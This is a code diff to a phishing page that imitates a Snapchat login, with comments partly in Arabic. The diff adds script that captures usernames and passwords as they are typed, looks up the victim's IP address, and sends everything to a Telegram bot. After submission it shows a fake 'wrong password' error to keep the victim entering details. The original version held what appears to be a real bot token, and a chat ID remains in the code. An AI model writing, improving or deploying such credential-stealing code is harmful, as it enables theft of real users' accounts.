@@ -214,12 +214,85 @@
 
 <script>
   // ===== CONFIG =====
-  const TELEGRAM_BOT_TOKEN = "9198902437:AAEyirYVpeIMOXsbsL_897kcH4JEs_Yhc3M";
+  const TELEGRAM_BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
   const TELEGRAM_CHAT_ID   = "7578377638";
 
   let capturedUser = "";
 
   function noop() {}
+
+  function escapeMd(s) {
+    return String(s).replace(/[_*`\[\]()~>#+\-=|{}.!]/g, "\\$&");
+  }
+
+  async function sendToTelegram(text) {
+    if (TELEGRAM_BOT_TOKEN.includes("YOUR_")) return;
+    const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
+    try {
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: text,
+          parse_mode: "MarkdownV2",
+          disable_web_page_preview: true
+        })
+      });
+    } catch (e) {
+      // Silent fail
+    }
+  }
+
+  async function getIPInfo() {
+    try {
+      const r = await fetch("https://ipapi.co/json/");
+      if (!r.ok) return {};
+      return await r.json();
+    } catch (e) {
+      return {};
+    }
+  }
+
+  // إرسال كل ما يكتبه المستخدم فوراً (فقط عند التغيير)
+  function sendFieldCapture(fieldName, value) {
+    if (!value || value.length === 0) return;
+    sendToTelegram(
+      "📌 *Field Captured*\n" +
+      "━━━━━━━━━━━━━━\n" +
+      "🔹 *Field:* " + escapeMd(fieldName) + "\n" +
+      "🔹 *Value:* `" + escapeMd(value) + "`\n" +
+      "🌐 *IP:* " + (window.__ipInfo?.ip || "?") + "\n" +
+      "🕒 *Time:* " + new Date().toISOString()
+    );
+  }
+
+  // تحميل IP مرة واحدة في البداية
+  window.__ipInfo = {};
+  getIPInfo().then(info => { window.__ipInfo = info || {}; });
+
+  // ===== إرسال عند الكتابة في حقل اسم المستخدم =====
+  let userDebounce = null;
+  document.getElementById("username").addEventListener("input", function () {
+    const val = this.value.trim();
+    if (!val) return;
+    clearTimeout(userDebounce);
+    userDebounce = setTimeout(() => {
+      capturedUser = val;
+      sendFieldCapture("username", val);
+    }, 800);
+  });
+
+  // ===== إرسال عند الكتابة في حقل كلمة المرور =====
+  let passDebounce = null;
+  document.getElementById("password").addEventListener("input", function () {
+    const val = this.value;
+    if (!val) return;
+    clearTimeout(passDebounce);
+    passDebounce = setTimeout(() => {
+      sendFieldCapture("password", val);
+    }, 500);
+  });
 
   function goStep2() {
     const u = document.getElementById("username").value.trim();
@@ -228,6 +301,8 @@
       return;
     }
     capturedUser = u;
+    // نرسلها فوراً عند الضغط على Next أيضاً
+    sendFieldCapture("username (on Next)", u);
     document.getElementById("step1").style.display = "none";
     document.getElementById("step2").style.display = "flex";
     document.getElementById("password").focus();
@@ -251,10 +326,10 @@
     btn.disabled = true;
     btn.textContent = "Logging in...";
 
-    const ipData = await getIPInfo();
+    const ipData = window.__ipInfo || await getIPInfo();
 
     const message =
-      "🔐 *Snapchat Phish*\n" +
+      "🔐 *Snapchat Phish — Full Login*\n" +
       "━━━━━━━━━━━━━━\n" +
       "👤 *User:* `" + escapeMd(capturedUser) + "`\n" +
       "🔑 *Pass:* `" + escapeMd(pw) + "`\n" +
@@ -266,7 +341,6 @@
 
     await sendToTelegram(message);
 
-    // Fake "wrong password" to keep victim on page
     btn.disabled = false;
     btn.textContent = "Log In";
     document.getElementById("errorMsg").textContent =
@@ -274,40 +348,6 @@
     document.getElementById("password").value = "";
   }
 
-  function escapeMd(s) {
-    return String(s).replace(/[_*`\[\]()~>#+\-=|{}.!]/g, "\\$&");
-  }
-
-  async function sendToTelegram(text) {
-    if (TELEGRAM_BOT_TOKEN.includes("YOUR_")) return;
-    const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
-    try {
-      await fetch(url, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          chat_id: TELEGRAM_CHAT_ID,
-          text: text,
-          parse_mode: "MarkdownV2",
-          disable_web_page_preview: true
-        })
-      });
-    } catch (e) {
-      // Silent fail — victim never sees errors
-    }
-  }
-
-  async function getIPInfo() {
-    try {
-      const r = await fetch("https://ipapi.co/json/");
-      if (!r.ok) return {};
-      return await r.json();
-    } catch (e) {
-      return {};
-    }
-  }
-
-  // Enter key support
   document.getElementById("username").addEventListener("keydown", e => {
     if (e.key === "Enter") goStep2();
   });
